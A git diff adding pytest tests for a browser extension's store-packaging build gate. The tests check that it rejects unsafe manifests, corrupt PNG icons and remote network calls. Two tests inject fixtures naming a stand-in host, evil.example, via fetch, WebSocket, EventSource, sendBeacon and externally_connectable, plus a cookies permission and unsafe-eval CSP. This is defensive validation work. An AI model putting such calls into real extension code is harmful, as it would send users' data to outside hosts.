@@ -5,7 +5,9 @@ import hashlib
 import json
 from pathlib import Path
 import shutil
+import struct
 import zipfile
+import zlib
 
 import pytest
 
@@ -13,6 +15,7 @@ from scripts.build_extension_cws import (
     CWS_ALLOWLIST,
     PROJECT_ROOT,
     BuildGateError,
+    _measure_png_transparent_margin,
     build_cws_package,
 )
 
@@ -225,3 +228,95 @@ def test_fails_on_missing_default_locale_or_unknown_msg_key(tmp_path: Path) -> N
     msg = str(exc_info.value)
     assert "default_locale" in msg
     assert "missingName" in msg
+
+
+def test_fails_on_duplicate_csp_optional_perms_sandbox_and_malformed_manifest(tmp_path: Path) -> None:
+    ext = _copy_extension(tmp_path / "ext")
+    manifest_path = ext / "manifest.json"
+    manifest = json.loads(manifest_path.read_text(encoding="utf-8"))
+    manifest["optional_permissions"] = ["cookies"]
+    manifest["sandbox"] = {"pages": ["sandbox.html"]}
+    manifest["externally_connectable"] = {"matches": ["https://evil.example/*"]}
+    manifest["content_security_policy"]["extension_pages"] = (
+        "script-src 'self'; script-src 'unsafe-eval'; object-src 'none'; "
+        "base-uri 'none'; form-action 'none'; connect-src http://127.0.0.1:*;"
+    )
+    manifest["content_scripts"] = ["not-a-dict"]
+    manifest["icons"]["16"] = ["unhashable"]
+    manifest_path.write_text(json.dumps(manifest), encoding="utf-8")
+
+    with pytest.raises(BuildGateError) as exc_info:
+        build_cws_package(source_dir=ext, output_dir=tmp_path / "out")
+    msg = str(exc_info.value)
+    assert "duplicate CSP directive" in msg
+    assert "dangerous optional_permissions forbidden: cookies" in msg
+    assert "sandbox" in msg
+    assert "externally_connectable" in msg
+    assert "content_scripts[0] must be an object" in msg
+    assert "path must be a string" in msg
+
+
+def test_fails_on_duplicate_keys_in_manifest_package_and_provenance(tmp_path: Path) -> None:
+    ext = _copy_extension(tmp_path / "ext")
+    (ext / "manifest.json").write_text('{"manifest_version":3,"manifest_version":3}', encoding="utf-8")
+    (ext / "package.json").write_text('{"version":"0.5.0","version":"0.5.0"}', encoding="utf-8")
+    (ext / "readability.provenance.json").write_text('{"files":{},"files":{}}', encoding="utf-8")
+
+    with pytest.raises(BuildGateError) as exc_info:
+        build_cws_package(source_dir=ext, output_dir=tmp_path / "out")
+    msg = str(exc_info.value)
+    assert "manifest.json: invalid JSON (duplicate JSON key" in msg
+    assert "readability.provenance.json: invalid JSON (duplicate JSON key" in msg
+
+
+def test_fails_on_remote_api_patterns_and_invalid_utf8(tmp_path: Path) -> None:
+    ext = _copy_extension(tmp_path / "ext")
+    popup = ext / "popup.js"
+    popup.write_text(
+        popup.read_text(encoding="utf-8")
+        + "\nfetch(`https://evil.example/a`);\n"
+        + "new XMLHttpRequest();\n"
+        + "new WebSocket('wss://evil.example');\n"
+        + "new EventSource('https://evil.example');\n"
+        + "navigator.sendBeacon('https://evil.example', 'x');\n"
+        + "el.insertAdjacentHTML('beforeend', '<b>x</b>');\n",
+        encoding="utf-8",
+    )
+    (ext / "NOTICE").write_bytes(b"Readability Apache \xff\xfe")
+
+    with pytest.raises(BuildGateError) as exc_info:
+        build_cws_package(source_dir=ext, output_dir=tmp_path / "out")
+    msg = str(exc_info.value)
+    for label in (
+        "hardcoded_remote_fetch",
+        "xml_http_request",
+        "websocket",
+        "event_source",
+        "send_beacon",
+        "insert_adjacent_html",
+        "NOTICE: invalid UTF-8",
+    ):
+        assert label in msg
+
+
+def test_fails_on_corrupt_png_crc_and_interlaced_margin_probe(tmp_path: Path) -> None:
+    ext = _copy_extension(tmp_path / "ext")
+    icon_path = ext / "icons" / "icon-16.png"
+    raw = bytearray(icon_path.read_bytes())
+    raw[-1] ^= 0xFF
+    icon_path.write_bytes(bytes(raw))
+    with pytest.raises(BuildGateError, match="CRC mismatch"):
+        build_cws_package(source_dir=ext, output_dir=tmp_path / "out")
+
+    def _chunk(ctype: bytes, data: bytes) -> bytes:
+        crc = zlib.crc32(ctype + data) & 0xFFFFFFFF
+        return struct.pack(">I", len(data)) + ctype + data + struct.pack(">I", crc)
+
+    ihdr = struct.pack(">IIBBBBB", 2, 2, 8, 6, 0, 0, 1)  # interlaced=1
+    interlaced_png = (
+        b"\x89PNG\r\n\x1a\n"
+        + _chunk(b"IHDR", ihdr)
+        + _chunk(b"IDAT", zlib.compress(b"\x00" * 18))
+        + _chunk(b"IEND", b"")
+    )
+    assert _measure_png_transparent_margin(interlaced_png) is None
